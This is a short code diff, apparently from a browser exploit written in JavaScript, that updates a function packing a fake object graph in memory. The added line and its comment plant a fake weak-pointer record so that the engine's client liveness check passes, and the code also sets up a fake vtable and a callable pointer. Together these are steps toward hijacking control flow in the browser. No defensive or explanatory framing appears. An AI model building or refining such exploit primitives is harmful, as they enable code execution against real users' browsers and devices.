@@ -60,6 +60,10 @@ function k1_sj_ok(rip, rsp, cw, mx) {
 
 // 14.20 pack_callback_graph_stage bytes; fake vtable = fr_fake_client_vt,
 // callable = backing + K1_STAGE_K, property_pointer = fr_cf + 0xa0.
+// v11 adds W64(0x20, wrapper): the fake client's weakPtrFactory.m_impl
+// (client+8 = graph+0x20) points to the fake WeakPtrImpl at graph+0x80
+// (m_ptr = fake client at graph+0x18), so a `contains(client)` check in
+// iterateClients sees a live client instead of a null factory.
 function k1_pack_graph(stageView, backing, propertyPointer, callable) {
   const off = K1_STAGE_GRAPH;
   const base = backing + K1_STAGE_GRAPH;
@@ -75,6 +79,7 @@ function k1_pack_graph(stageView, backing, propertyPointer, callable) {
   W64(8, propertyPointer);
   W64(0x10, 0);
   W64(0x18, fr_fake_client_vt);
+  W64(0x20, wrapper);
   W64(0x28, 0x100);
   W32(0x30, 1);
   W32(0x34, 0);
